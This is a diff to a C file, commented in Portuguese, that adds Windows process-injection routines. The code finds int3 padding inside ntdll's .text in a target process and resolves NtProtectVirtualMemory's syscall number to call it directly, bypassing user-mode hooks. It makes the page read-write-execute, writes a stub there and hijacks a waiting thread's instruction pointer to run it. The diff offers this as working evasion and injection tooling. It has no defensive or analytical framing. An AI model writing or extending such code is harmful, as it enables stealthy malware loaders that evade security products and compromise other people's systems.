@@ -128,4 +128,49 @@ static int ghost_poke_smem(HANDLE hp, DWORD tid, unsigned long long stub_va, Sys
     return good;
 }
 
+
+// ---------------------------------------------------------------------------------------------------
+// v1.21) SMC: stub DENTRO da .text de um modulo assinado (ntdll). Procura um "padding" de int3 (0xCC) de
+// 24 bytes, torna a pagina RWX por NtProtectVirtualMemory (syscall), escreve o stub e faz o poke.
+// ---------------------------------------------------------------------------------------------------
+typedef NTSTATUS(NTAPI* pNtProtectVirtualMemory)(HANDLE, PVOID*, SIZE_T*, unsigned long, unsigned long*);
+
+static unsigned long long smc_find_padding(HANDLE hp, unsigned long long base, unsigned long long size) {
+    unsigned char buf[0x1000];
+    for (unsigned long long off = 0x1000; off + 24 < size; off += 0x1000) {
+        SIZE_T got = 0;
+        if (!ReadProcessMemory(hp, (LPCVOID)(uintptr_t)(base + off), buf, sizeof(buf), &got) || got < 64) continue;
+        int run = 0;
+        for (SIZE_T i = 0; i < got; i++) {
+            if (buf[i] == 0xCC || buf[i] == 0x00) { run++; if (run >= 24) return base + off + i - 23; }
+            else run = 0;
+        }
+    }
+    return 0;
+}
+
+static int ghost_poke_smc(HANDLE hp, DWORD tid, unsigned long long mod_base, unsigned long long mod_size,
+                          SysStubs* sy) {
+    unsigned long long pad = smc_find_padding(hp, mod_base, mod_size);
+    printf("SMC: padding de 24 bytes em 0x%llX (modulo base 0x%llX)\n", pad, mod_base);
+    if (!pad) return 0;
+    // NtProtectVirtualMemory (syscall direto) -> RWX na pagina do padding
+    HMODULE nt = GetModuleHandleA("ntdll.dll");
+    PVOID fn = nt ? (PVOID)GetProcAddress(nt, "NtProtectVirtualMemory") : NULL;
+    unsigned long ssn = 0;
+    if (!fn || !resolve_ssn(fn, &ssn)) { printf("SMC: NtProtectVirtualMemory nao resolvido\n"); return 0; }
+    pNtProtectVirtualMemory prot = (pNtProtectVirtualMemory)make_sys_stub(ssn);
+    void* pbase = (void*)(uintptr_t)(pad & ~0xFFFULL);
+    SIZE_T psize = 0x1000;
+    unsigned long old = 0;
+    NTSTATUS st = prot(hp, &pbase, &psize, PAGE_EXECUTE_READWRITE, &old);
+    printf("SMC: NtProtectVirtualMemory NTSTATUS=0x%08lX (old=0x%lX)\n", (unsigned long)st, old);
+    if (st < 0) return 0;
+    // ghost poke com RIP no padding (a thread tem de estar em espera - checado pelo chamador)
+    int ok = ghost_poke_smem(hp, tid, pad, sy);
+    printf("SMC: poke no padding=%d (stub na .text do modulo assinado)\n", ok);
+    if (ok) { unsigned long o2 = 0; prot(hp, &pbase, &psize, old ? old : PAGE_EXECUTE_READ, &o2); }
+    return ok;
+}
+
 #endif
